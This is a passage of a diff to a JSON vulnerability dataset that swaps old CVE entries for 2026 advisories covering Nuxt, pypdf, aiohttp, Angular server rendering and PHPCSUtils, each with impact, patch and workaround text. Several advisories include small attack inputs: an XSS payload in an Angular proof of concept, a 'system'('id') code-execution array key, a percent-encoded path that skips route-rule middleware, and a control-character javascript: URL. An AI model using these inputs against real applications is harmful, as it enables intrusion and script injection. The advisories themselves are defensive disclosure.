`swr` response caching is attached to server routes by Nitro's router, which matches case-sensitively. A case variant is still rendered with its route rules applied, but its response is not cached.\n- Rules that a deployment preset compiles into platform configuration (for example Vercel's `config.json` or Netlify's `_redirects` and `_headers`) are matched by the platform. Once a request reaches the Nuxt server, the rules are applied as described above.\n- If `sensitive` is set only in `app/router.options.ts`, the server follows the `nuxt.config` value. In that configuration route rules can only apply to more paths, never fewer.\n\n## Workarounds\n\nUpgrade to `nuxt@4.6.2`. If you cannot upgrade, including on Nuxt 3:\n\n1. Set `router: { options: { sensitive: true } }` in `nuxt.config`, so pages are only served for the exact case of their route.\n2. Alternatively, enforce access control in server middleware or route middleware rather than relying on a `redirect` route rule, and set security headers for every response rather than per route.",
+      "cvssScore": 6.3,
+      "severity": "Medium",
+      "published": "2026-10-22",
+      "modified": "2026-10-22",
+      "cwe": {
+        "cwe_id": "CWE-178",
+        "name": "Improper Handling of Case Sensitivity"
+      },
+      "references": [
+        "https://github.com/nuxt/nuxt/security/advisories/GHSA-vjh5-4x84-xrqp",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-114132",
+        "https://github.com/nuxt/nuxt/commit/f6cfee52cf9576ddc4f4ee83b486969328b358f8",
+        "https://github.com/nuxt/nuxt/releases/tag/v4.6.2",
+        "https://github.com/advisories/GHSA-vjh5-4x84-xrqp"
+      ],
+      "vulnerableProducts": [
+        "nuxt npm",
+        "@nuxt/nitro-server npm"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-114133",
+      "summary": "## Impact\n\n`useHeadSafe` restricts head input to an allowlist of safe tags and attributes. For example, `bodyAttrs` is limited to `class` and `style`, event handler attributes are removed, and `<script>` tags are only kept for JSON types.\n\nWhen `useHeadSafe` is called inside a server island (a `.server.vue` component or page, or a component rendered with `<NuxtIsland>`), the island renderer serialises the raw input of every head entry into the island response without the option that marks it as safe input. `<NuxtIsland>` then pushes that input into the page's head as a regular entry, both during server rendering and when hydrating or refetching on the client.\n\nAs a result, input that `useHeadSafe` would normally strip (such as `bodyAttrs.onload` or executable `<script>` content) is rendered into the page. If an application passes user-controlled data to `useHeadSafe` inside a server island, an attacker who controls that data can achieve stored cross-site scripting on the application's origin.\n\n```vue\n<!-- components/AuthorMeta.server.vue -->\n<script setup lang=\"ts\">\nconst { data: author } = await useFetch('/api/author')\n// author.value.head is user-authored, e.g. { bodyAttrs: { onload: '...' } }\nuseHeadSafe(author.value.head)\n</script>\n```\n\n## Mitigating factors\n\n- Server components are experimental. They are only active when the application defines a `.server.vue` component or page, or enables `experimental.componentIslands` and renders `<NuxtIsland>`.\n- Exploitation requires the application to pass attacker-controlled data to `useHeadSafe` inside a server island. `useHeadSafe` called from regular (non-island) components and pages is not affected.\n\n## Affected versions\n\n`nuxt` `>=3.13.0`, when head support for server islands was introduced. Nuxt 2 is not affected.\n\n## Patches\n\nFixed in `nuxt@4.6.2`. Nuxt 3 reached end of life on 31 July 2026 and will not receive a fix.\n\nPatched releases apply Unhead's safe input filtering to `useHeadSafe` entries on the server before they are added to the island response, so `islandResponse.head` (including what `render:island` hooks see) only contains input that `useHeadSafe` allows.\n\n## Workarounds\n\nUpgrade to `nuxt@4.6.2`. If you cannot upgrade, including on Nuxt 3:\n\n1. Call `useHeadSafe` with untrusted input from a regular component or page rather than from inside a server island.\n2. Alternatively, validate untrusted head input against your own allowlist before passing it to `useHeadSafe` inside a server island.",
       "cvssScore": 5.4,
       "severity": "Medium",
-      "published": "2026-10-08",
-      "modified": "2026-10-08",
+      "published": "2026-10-22",
+      "modified": "2026-10-22",
       "cwe": {
         "cwe_id": "CWE-79",
         "name": "Improper Neutralization of Input During Web Page Generation ('Cross-site Scripting')"
       },
       "references": [
-        "https://github.com/darylldoyle/svg-sanitizer/security/advisories/GHSA-9rjx-3jch-6vjf",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-107380",
-        "https://github.com/darylldoyle/svg-sanitizer/commit/23877db7e76f1e1df5c3e65ab30239219c3d2867",
-        "https://github.com/darylldoyle/svg-sanitizer/releases/tag/1.0.0",
-        "https://github.com/advisories/GHSA-9rjx-3jch-6vjf"
+        "https://github.com/nuxt/nuxt/security/advisories/GHSA-xfq5-w38q-pc2x",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-114133",
+        "https://github.com/nuxt/nuxt/commit/493565e99451a0f52330b1f6b979254a4a39e5d0",
+        "https://github.com/nuxt/nuxt/releases/tag/v4.6.2",
+        "https://github.com/advisories/GHSA-xfq5-w38q-pc2x"
       ],
       "vulnerableProducts": [
-        "enshrined/svg-sanitize composer"
+        "nuxt npm"
       ],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-0206",
-      "summary": "index.php in Francisco Burzi PHP-Nuke 5.3.1 and earlier, and possibly other versions before 5.5, allows remote attackers to execute arbitrary PHP code by specifying a URL to the malicious code in the file parameter.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-05-16",
-      "modified": null,
-      "cwe": null,
+      "id": "CVE-2026-114130",
+      "summary": "## Impact\n\nAn application that renders `<NuxtLink :to=\"...\">` with a value it does not control can be made to render an anchor whose `href` executes script in the application's origin when clicked.\n\nThis is an incomplete fix for [GHSA-934w-87qh-qr26](https://github.com/nuxt/nuxt/security/advisories/GHSA-934w-87qh-qr26) (CVE-2026-53722). It only affects applications running without a `pages/` directory, where `pages` resolves to `false` and Nuxt registers its own router in place of vue-router. Applications using vue-router are not affected.\n\nPrefixing `javascript:` with an ASCII C0 control character, for example `%01`, meant the value was not recognised as having a protocol. It was classified as an internal route and so never reached the protocol check added in GHSA-934w-87qh-qr26, and the router used for `pages: false` passed it through to the rendered `href` unchanged. Browsers strip the leading control character and run the result as a script URL.\n\nBoth `<NuxtLink custom>` and the default anchor are affected, and the `href` is present in the server-rendered HTML.\n\n## Mitigating factors\n\n- The application must have `pages` disabled (no `pages/` directory, or `pages: false`).\n- The application must bind untrusted input to `:to`.\n- A victim must click the rendered link.\n\n## Affected versions\n\n`nuxt` `<4.6.0`, including all Nuxt 3 releases. Versions before `4.4.7` and `3.21.7` are also affected by GHSA-934w-87qh-qr26.\n\n## Patches\n\nFixed in `nuxt@4.6.0`. Nuxt 3 reached end of life on 31 July 2026 and will not receive a fix.\n\nAnchor `href` values are now checked for script-capable protocols wherever they are rendered, including the router used when `pages` is disabled. Protocol detection also moved to the platform `URL` parser, so a URL is classified the same way the browser will read it.\n\n## Workarounds\n\nUpgrade to `nuxt@4.6.0` or later. If you cannot upgrade, including on Nuxt 3, validate values before binding them to `:to`, for example by rejecting anything that is not a path beginning with a single `/`.",
+      "cvssScore": 2.3,
+      "severity": "Low",
+      "published": "2026-10-22",
+      "modified": "2026-10-22",
+      "cwe": {
+        "cwe_id": "CWE-79",
+        "name": "Improper Neutralization of Input During Web Page Generation ('Cross-site Scripting')"
+      },
       "references": [
-        "http://marc.info/?l=bugtraq&m=101121913914205&w=2",
-        "http://www.kb.cert.org/vuls/id/221683",
-        "http://www.securityfocus.com/bid/3889",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/7914",
-        "http://marc.info/?l=bugtraq&m=101121913914205&w=2"
+        "https://github.com/nuxt/nuxt/security/advisories/GHSA-jjm6-p2m9-9w4x",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-114130",
+        "https://github.com/nuxt/nuxt/pull/36459",
+        "https://github.com/nuxt/nuxt/commit/355ed9565127ff9b1453deb7160059ed55b3cb85",
+        "https://github.com/nuxt/nuxt/commit/df46569d5d3c7a7799de54c328634168fbae70bb"
       ],
-      "vulnerableProducts": [],
+      "vulnerableProducts": [
+        "nuxt npm"
+      ],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-0977",
-      "summary": "Buffer overflow in Microsoft File Transfer Manager (FTM) ActiveX control before 4.0 allows remote attackers to execute arbitrary code via a long TS value.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-09-24",
-      "modified": null,
-      "cwe": null,
+      "id": "CVE-2026-114131",
+      "summary": "### Summary\n\nNuxt compared `routeRules` keys against the raw request path, without decoding percent-encoding, while the router decodes parameters when it resolves a route. A request whose path is percent-encoded can therefore resolve to a page while failing to match the route rule meant to protect it, so the rule's `appMiddleware` never runs, including during server rendering.\n\n### Impact\n\nFor a page served through a dynamic or catch-all route, an attacker can percent-encode a character in the path to skip the rule:\n\n```ts\nexport default defineNuxtConfig({\n  routeRules: {\n    '/users/admin': { appMiddleware: 'auth' },\n  },\n})\n```\n\nRequesting `/users/%61dmin` still renders `app/pages/users/[id].vue` with `id` decoded to `admin`, but the rule keyed `/users/admin` does not match, so `auth` does not run and the server renders and returns the gated page to an unauthenticated visitor. No privileges and no user interaction are required, and only ASCII characters are involved.\n\nPurely static ASCII routes are not affected: static segments are matched without decoding, so a request for `/%61dmin` does not resolve to the page registered at `/admin` and 404s instead of rendering.\n\nThe rule keys affected are the ones carried in the app manifest and consumed by the app: `appMiddleware`, `redirect`, `appLayout`, `ssr`, `prerender`, and the payload flags derived from `cache`, `isr` and `swr`.\n\nIf you have pinned or overridden dependency versions below what your Nuxt release declares, a release outside the affected ranges can still be exposed, so do not conclude from a single reproduction that you are unaffected.\n\n### Patches\n\nReleases from `4.4.4` and `3.21.4` are not affected, because their dependency floor requires a version of the underlying HTTP layer that normalises percent-encoding in the request path before routing, which removes the mismatch in a default install.\n\nThe comparison itself is fixed in `nuxt@4.5.2` and `nuxt@3.21.11`: route-rule keys and lookup paths are now decoded (and, unless `router.options.sensitive` is set, case-folded) before they are compared. Reserved escapes such as `%2F` are left encoded, so decoding cannot introduce extra path segments, and paths that cannot be decoded are matched verbatim. Upgrading to those releases is recommended, since it fixes the comparison rather than relying on a dependency to normalise the input, and it also restores route rules for pages whose paths contain non-ASCII characters.\n\n### Workarounds\n\nIf you cannot upgrade, do not rely on a `routeRules` key alone to protect a route. Attach the middleware to the page itself, which binds it to the resolved route rather than to the raw path string:\n\n```vue\n<script setup lang=\"ts\">\ndefinePageMeta({ middleware: 'auth' })\n</script>\n```\n\n### Credits\n\nThanks to @sushi-gif, whose report that route rules keyed with non-ASCII paths never match the routes generated for those pages prompted the review that found this issue.",
+      "cvssScore": 6.5,
+      "severity": "Medium",
+      "published": "2026-10-22",
+      "modified": "2026-10-22",
+      "cwe": {
+        "cwe_id": "CWE-436",
+        "name": "Interpretation Conflict"
+      },
       "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2002-08/0189.html",
-        "http://archives.neohapsis.com/archives/bugtraq/2002-08/0189.html"
+        "https://github.com/nuxt/nuxt/security/advisories/GHSA-6gq8-jgmh-3ffp",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-114131",
+        "https://github.com/nuxt/nuxt/commit/81f86ac5ee82bb1a9b887e59f3bc84624d711497",
+        "https://github.com/nuxt/nuxt/commit/9123ed850c468a7424a868c20d0d49a5507d32e5",
+        "https://github.com/nuxt/nuxt/releases/tag/v3.21.11"
       ],
-      "vulnerableProducts": [],
+      "vulnerableProducts": [
+        "nuxt npm"
+      ],
       "isExploited": false
     },
     {
-      "id": "CVE-2004-0129",
-      "summary": "Directory traversal vulnerability in export.php in phpMyAdmin 2.5.5 and earlier allows remote attackers to read arbitrary files via .. (dot dot) sequences in the what parameter.",
+      "id": "CVE-2026-113789",
+      "summary": "### Impact\n\nAn attacker who uses this vulnerability can craft a PDF which leads to large memory usage and/or long runtimes. This requires retrieving the form fields of a document.\n\n### Patches\n\nThis has been fixed in [pypdf==6.21.0](https://github.com/py-pdf/pypdf/releases/tag/6.21.0).\n\n### Workarounds\n\nIf you cannot upgrade yet, consider applying the changes from PR [#4219](https://github.com/py-pdf/pypdf/pull/4219).",
+      "cvssScore": 6,
+      "severity": "Medium",
+      "published": "2026-10-22",
+      "modified": "2026-10-22",
+      "cwe": {
+        "cwe_id": "CWE-400",
+        "name": "Uncontrolled Resource Consumption"
+      },
+      "references": [
+        "https://github.com/py-pdf/pypdf/security/advisories/GHSA-6vvc-x485-93v7",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-113789",
+        "https://github.com/py-pdf/pypdf/pull/4219",
+        "https://github.com/py-pdf/pypdf/commit/5ef728f0e16d225c853e89f861ba0a67402fe3f2",
+        "https://github.com/py-pdf/pypdf/releases/tag/6.21.0"
+      ],
+      "vulnerableProducts": [
+        "pypdf pip"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-111748",
+      "summary": "### Summary\n\nAn attacker sending an absolute-form request can spoof the scheme used.\n\n### Impact\n\nIf user code depends on the `Request.scheme` attribute for anything security related, an attacker may be able to circumvent this logic, tricking the application into thinking a connection is encrypted when it is not, or vice versa.\n\n### Workaround\n\nA WAF rule to reject absolute-form requests (legitimate requests should only use this form for proxies).",
+      "cvssScore": 6.3,
+      "severity": "Medium",
+      "published": "2026-10-20",
+      "modified": "2026-10-20",
+      "cwe": {
+        "cwe_id": "CWE-807",
+        "name": "Reliance on Untrusted Inputs in a Security Decision"
+      },
+      "references": [
+        "https://github.com/aio-libs/aiohttp/security/advisories/GHSA-f9xw-jh8m-3mwq",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-111748",
+        "https://github.com/aio-libs/aiohttp/commit/6d4e7b01f9b951aa084a75d7356e907d4ee80411",
+        "https://github.com/aio-libs/aiohttp/releases/tag/v3.14.4",
+        "https://github.com/advisories/GHSA-f9xw-jh8m-3mwq"
+      ],
+      "vulnerableProducts": [
+        "aiohttp pip"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-111749",
+      "summary": "### Summary\n\nA subdomain can remove the Host-Only flag from an existing cookie to a parent domain.\n\n### Impact\n\nA user accessing untrusted subdomains could see their Host-Only protections stripped from cookies. Given most usecases won't reflect these cookies to a browser, the impact is limited.",
+      "cvssScore": 2.3,
+      "severity": "Low",
+      "published": "2026-10-20",
+      "modified": "2026-10-20",
+      "cwe": {
+        "cwe_id": "CWE-565",
+        "name": "Reliance on Cookies without Validation and Integrity Checking"
+      },
+      "references": [
+        "https://github.com/aio-libs/aiohttp/security/advisories/GHSA-gx76-c99x-2c96",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-111749",
+        "https://github.com/aio-libs/aiohttp/commit/6a07c171ef9f3be583e2907dcd1931372efca8d6",
+        "https://github.com/aio-libs/aiohttp/releases/tag/v3.14.4",
+        "https://github.com/advisories/GHSA-gx76-c99x-2c96"
+      ],
+      "vulnerableProducts": [
+        "aiohttp pip"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-111065",
+      "summary": "### Summary\n\nAn overflow in Max-Age processing can skip closing a connection.\n\n### Impact\n\nAn attacker may be able to exhaust the connection pool temporarily, until garbage collection resolves the connections.",
+      "cvssScore": 6.9,
+      "severity": "Medium",
+      "published": "2026-10-20",
+      "modified": "2026-10-20",
+      "cwe": {
+        "cwe_id": "CWE-770",
+        "name": "Allocation of Resources Without Limits or Throttling"
+      },
+      "references": [
+        "https://github.com/aio-libs/aiohttp/security/advisories/GHSA-6cjc-53gc-5rqm",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-111065",
+        "https://github.com/aio-libs/aiohttp/commit/9dd8eaf4e31f1237ef2c1574a8c82a739fca5805",
+        "https://github.com/aio-libs/aiohttp/releases/tag/v3.14.4",
+        "https://github.com/advisories/GHSA-6cjc-53gc-5rqm"
+      ],
+      "vulnerableProducts": [
+        "aiohttp pip"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-111750",
+      "summary": "### Summary\n\nThe pure Python parser is vulnerable to an HTTP request smuggling attack.\n\n### Impact\n\nIf users are using the Python parser (`AIOHTTP_NO_EXTENSIONS`, or not a standard wheel installed), then an application may be vulnerable to a request smuggling attack.\n\n### Workaround\n\nSwitch to the default C parser.",
+      "cvssScore": 6.3,
+      "severity": "Medium",
+      "published": "2026-10-20",
+      "modified": "2026-10-20",
+      "cwe": {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests ('HTTP Request/Response Smuggling')"
+      },
+      "references": [
+        "https://github.com/aio-libs/aiohttp/security/advisories/GHSA-pqxq-w44r-73xw",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-111750",
+        "https://github.com/aio-libs/aiohttp/commit/9b27347e61454d9f8ca2055f4c67a37dee336e83",
+        "https://github.com/aio-libs/aiohttp/releases/tag/v3.14.4",
+        "https://github.com/advisories/GHSA-pqxq-w44r-73xw"
+      ],
+      "vulnerableProducts": [
+        "aiohttp pip"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-0266",
+      "summary": "SQL injection vulnerability in the \"public message\" capability (public_message) for Php-Nuke 6.x to 7.1.0 allows remote attackers to obtain the administrator password via the c_mid parameter.",
       "cvssScore": 5,
       "severity": "Medium",
-      "published": "2004-03-03",
+      "published": "2004-11-23",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://marc.info/?l=bugtraq&m=107582619125932&w=2",
-        "http://secunia.com/advisories/10769",
-        "http://security.gentoo.org/glsa/glsa-200402-05.xml",
-        "http://sourceforge.net/forum/forum.php?forum_id=350228",
-        "http://www.osvdb.org/3800"
+        "http://marc.info/?l=bugtraq&m=107635110327066&w=2",
+        "http://www.securityfocus.com/bid/9615",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/15080",
+        "http://marc.info/?l=bugtraq&m=107635110327066&w=2",
+        "http://www.securityfocus.com/bid/9615"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2003-0820",
-      "summary": "Microsoft Word 97, 98(J), 2000, and 2002, and Microsoft Works Suites 2001 through 2004, do not properly check the length of the \"Macro names\" data value, which could allow remote attackers to execute arbitrary code via a buffer overflow attack.",
+      "id": "CVE-2004-0267",
+      "summary": "The (1) inoregupdate, (2) uniftest, or (3) unimove scripts in eTrust InoculateIT for Linux 6.0 allow local users to overwrite arbitrary files via a symlink attack on files in /tmp.",
+      "cvssScore": 2.1,
+      "severity": "Low",
+      "published": "2004-11-23",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=107635584431518&w=2",
+        "http://secunia.com/advisories/10833",
+        "http://www.excluded.org/advisories/advisory10.txt",
+        "http://www.osvdb.org/4735",
+        "http://www.osvdb.org/4855"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0904",
+      "summary": "Voyager web server 2.01B in the demo disks for QNX 405 stores sensitive web client information in the .photon directory in the web document root, which allows remote attackers to obtain that information.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2000-12-19",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.securityfocus.com/archive/1/79956",
+        "http://www.securityfocus.com/bid/1648",
+        "http://www.securityfocus.com/archive/1/79956",
+        "http://www.securityfocus.com/bid/1648"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-88060",
+      "summary": "### Summary\nAn XSS vulnerability exists in `@angular/platform-server` during server-side rendering (SSR) HTML serialization when traversing ancestor tags across `<template>` element boundaries. When an application renders untrusted user input within raw-text tags (`<xmp>`, `<style>`, `<script>`), comments, or text nodes inside a `<template>` that is nested within a fallback raw-content element (`<noscript>`, `<iframe>`, `<noembed>`, `<noframes>`), matching closing tags (e.g., `</noscript>`) are not escaped during HTML serialization. When rendered in a browser, this unescaped closing tag prematurely terminates the fallback container and executes trailing markup as active DOM elements.\n\n### Technical Description\nIn HTML5 parsing, fallback raw-content elements (`<noscript>`, `<iframe>`, `<noembed>`, `<noframes>`) place the browser's tokenizer into `RAWTEXT` mode. In this mode, inner content is parsed as literal text until an end tag matching the container tag name (e.g., `</noscript>`) is encountered.\n\nTo prevent XSS breakout vectors during SSR serialization, the DOM serializer inspects a node's ancestors to escape any matching fallback closing tags (`</tag` -> `&lt;/tag`). However:\n1. Per DOM specifications, the children of a `<template>` element reside in a separate `DocumentFragment` (`template.content`), whose own `parentNode` is `null`.\n2. The serializer's ancestor traversal previously only inspected element nodes. When traversing upward from a node inside `template.content`, traversal terminated immediately at the `DocumentFragment` boundary.\n3. Because traversal stopped before reaching the outer document tree, enclosing fallback raw-content ancestors (such as `<noscript>` or `<iframe>`) were not discovered. As a result, closing sequences like `</noscript>` within `<template>` content were emitted unescaped.\n\n### Impact & Reachability\n* **Framework Guarantee Bypass**: Angular guarantees that standard text interpolation (`{{ userInput }}` bound as element text content) is safe by default without manual sanitization. This vulnerability bypasses that guarantee during SSR HTML serialization when untrusted input is interpolated inside template content within fallback containers.\n* **Template Authoring**: Writing literal `<xmp>` or `<style>` directly inside a component's `<template>` markup requires relaxed template schema checks (`CUSTOM_ELEMENTS_SCHEMA` or `NO_ERRORS_SCHEMA`). However, standard HTML comments and text nodes inside `<template>` within `<noscript>` are reachable without relaxed schemas.\n* **Imperative DOM Construction**: Components or directives that construct DOM structures imperatively via `Renderer2` bypass template compiler schema checks entirely and are unconditionally affected.\n\n### Proof of Concept (Minimal Reproduction)\n```ts\nimport { Component } from '@angular/core';\n\n@Component({\n  selector: 'app-root',\n  standalone: true,\n  template: `\n    <noscript>\n      <template>\n        <xmp>{{ payload }}</xmp>\n      </template>\n    </noscript>\n  `\n})\nexport class AppComponent {\n  // Attacker-controlled input bound via standard text interpolation\n  payload = '</noscript><img src=x onerror=alert(\"SSR_TEMPLATE_XSS\")>';\n}\n```\n**Vulnerable SSR Output**:\n```html\n<noscript><template><xmp></noscript><img src=x onerror=alert(\"SSR_TEMPLATE_XSS\")></xmp></template></noscript>\n```\n\n### Workarounds\n* Avoid rendering untrusted user input inside `<template>` elements nested within `<noscript>`, `<iframe>`, `<noembed>`, or `<noframes>` in server-rendered templates.\n* Avoid programmatic DOM assembly of `<template>` elements inside fallback containers when handling untrusted data.",
+      "cvssScore": 8.6,
+      "severity": "High",
+      "published": "2026-09-10",
+      "modified": "2026-09-10",
+      "cwe": {
+        "cwe_id": "CWE-79",
+        "name": "Improper Neutralization of Input During Web Page Generation ('Cross-site Scripting')"
+      },
+      "references": [
+        "https://github.com/angular/angular/security/advisories/GHSA-v3p8-whq6-r5jg",
+        "https://github.com/angular/angular/commit/73d8bbd27cb46495426d4132975a1355b47ad915",
+        "https://github.com/angular/angular/commit/89b20568dfaee1ec8e0b3bcf1872acdddd2f4fef",
+        "https://github.com/angular/angular/commit/ba3bc47b20b3d12f5eb141ec9c651373ae4d15e8",
+        "https://github.com/angular/domino/commit/04f987dc08ff3736b427f50941adf1722458528f"
+      ],
+      "vulnerableProducts": [
+        "@angular/platform-server npm"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-1984",
+      "summary": "Microsoft Internet Explorer 5.0.1 through 6.0 on Windows 2000 or Windows XP allows remote attackers to cause a denial of service (crash) via an OBJECT tag that contains a crafted CLASSID (CLSID) value of \"CLSID:00022613-0000-0000-C000-000000000046\".",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2002-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://seclists.org/bugtraq/2002/Jun/0303.html",
+        "http://www.securityfocus.com/bid/5094",
+        "http://seclists.org/bugtraq/2002/Jun/0303.html",
+        "http://www.securityfocus.com/bid/5094"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-1985",
+      "summary": "iSMTP 5.0.1 allows remote attackers to cause a denial of service via a long \"MAIL FROM\" command, possibly triggering a buffer overflow.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2002-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://online.securityfocus.com/archive/1/299232",
+        "http://www.iss.net/security_center/static/10577.php",
+        "http://www.nii.co.in/vuln/ismtp.html",
+        "http://www.securityfocus.com/bid/6151",
+        "http://online.securityfocus.com/archive/1/299232"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-1986",
+      "summary": "Perception LiteServe 2.0 through 2.0.1 allows remote attackers to obtain the source code of CGI scripts via an HTTP request with a trailing dot (\".\").",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2002-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/vulnwatch/2002-q4/0074.html",
+        "http://www.iss.net/security_center/static/10635.php",
+        "http://www.securityfocus.com/bid/6188",
+        "http://archives.neohapsis.com/archives/vulnwatch/2002-q4/0074.html",
+        "http://www.iss.net/security_center/static/10635.php"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-1987",
+      "summary": "Directory traversal vulnerability in view_source.jsp in Resin 2.1.2 allows remote attackers to read arbitrary files via a \"\\..\" (backslash dot dot).",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2002-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://online.securityfocus.com/archive/1/277225",
+        "http://www.iss.net/security_center/static/9351.php",
+        "http://www.securityfocus.com/bid/5031",
+        "http://online.securityfocus.com/archive/1/277225",
+        "http://www.iss.net/security_center/static/9351.php"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-1988",
+      "summary": "Resin 2.1.1 allows remote attackers to cause a denial of service (memory consumption and hang) via a URL with long variables for non-existent resources.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2002-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://online.securityfocus.com/archive/1/277232",
+        "http://www.iss.net/security_center/static/9352.php",
+        "http://www.securityfocus.com/bid/5032",
+        "http://online.securityfocus.com/archive/1/277232",
+        "http://www.iss.net/security_center/static/9352.php"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0466",
+      "summary": "The SVR4 /dev/wabi special device file in NetBSD 1.3.3 and earlier allows a local user to read or write arbitrary files on the disk associated with that device.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "1999-04-21",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.osvdb.org/905",
+        "http://www.osvdb.org/905"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0610",
+      "summary": "NetWin dMailWeb and cwMail 2.6g and earlier allows remote attackers to bypass authentication and use the server for mail relay via a username that contains a carriage return.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2000-06-23",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-06/0243.html",
+        "http://www.securityfocus.com/bid/1390",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/4770",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-06/0243.html",
+        "http://www.securityfocus.com/bid/1390"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0611",
+      "summary": "The default configuration of NetWin dMailWeb and cwMail trusts all POP servers, which allows attackers to bypass normal authentication and cause a denial of service.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2000-06-23",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-06/0243.html",
+        "http://www.securityfocus.com/bid/1391",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/4771",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-06/0243.html",
+        "http://www.securityfocus.com/bid/1391"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-65954",
+      "summary": "### Impact\n\nPHPCSUtils versions 1.0.0-alpha1 through 1.2.2 contain an arbitrary code execution vulnerability in `PHPCSUtils\\AbstractSniffs\\AbstractArrayDeclarationSniff::getActualArrayKey()`. The vulnerable method is reached by any sniff that extends `AbstractArrayDeclarationSniff` and calls `getActualArrayKey()`.\n\nRunning PHPCS over untrusted PHP code through such a sniff, for example, in a CI pipeline that lints pull requests, or on a developer machine reviewing third-party code, could lead to arbitrary command execution on the scanning host.\n\nThe vulnerability happens when the method determines the value of an array key using `eval()`. A maliciously crafted array key such as `'system'('id')` would be executed when the code was scanned.\n\n### Known attack vectors\n\nKnown code paths that reach the vulnerable method include the following PHPCSExtra sniffs:\n\n- `Universal.Arrays.DuplicateArrayKey`\n- `Universal.Arrays.MixedArrayKeyTypes`\n\nOther packages that call `AbstractArrayDeclarationSniff::getActualArrayKey()` may also be vulnerable.\n\n### Patches\n\nThis issue has been fixed in PHPCSUtils 1.2.3. We recommend all users upgrade to 1.2.3 or later.\n\n### Workaround\n\nUsers who cannot upgrade immediately can disable the sniffs that reach the vulnerable method by adding `<exclude>` tags to their custom ruleset (replace the placeholder standard and sniff names with the ones used in your setup):\n\n```xml\n<rule ref=\"Standard\">\n\t<exclude name=\"Standard.Category.SniffName\"/>\n</rule>\n```\n\nFor example, to disable the two PHPCSExtra sniffs listed under \"Known attack vectors\":\n\n```xml\n<rule ref=\"Universal\">\n\t<exclude name=\"Universal.Arrays.DuplicateArrayKey\"/>\n\t<exclude name=\"Universal.Arrays.MixedArrayKeyTypes\"/>\n</rule>\n```\n\nTo verify that the sniffs have been disabled, run PHPCS with the `-e` flag, which lists all the sniffs a standard will run. The excluded sniffs should no longer appear in the output:\n\n```\nphpcs -e --standard=/path/to/ruleset.xml\n```\n\n### Credits\n\nMany thanks to [@rodrigoprimo](https://github.com/rodrigoprimo) for responsibly disclosing this vulnerability.\n\n### How can I report a security bug?\n\nPlease report security vulnerabilities privately via [the \"Security and quality\" tab on the PHPCSUtils repository](https://github.com/PHPCSStandards/PHPCSUtils/security).",
+      "cvssScore": 8.6,
+      "severity": "High",
+      "published": "2026-09-29",
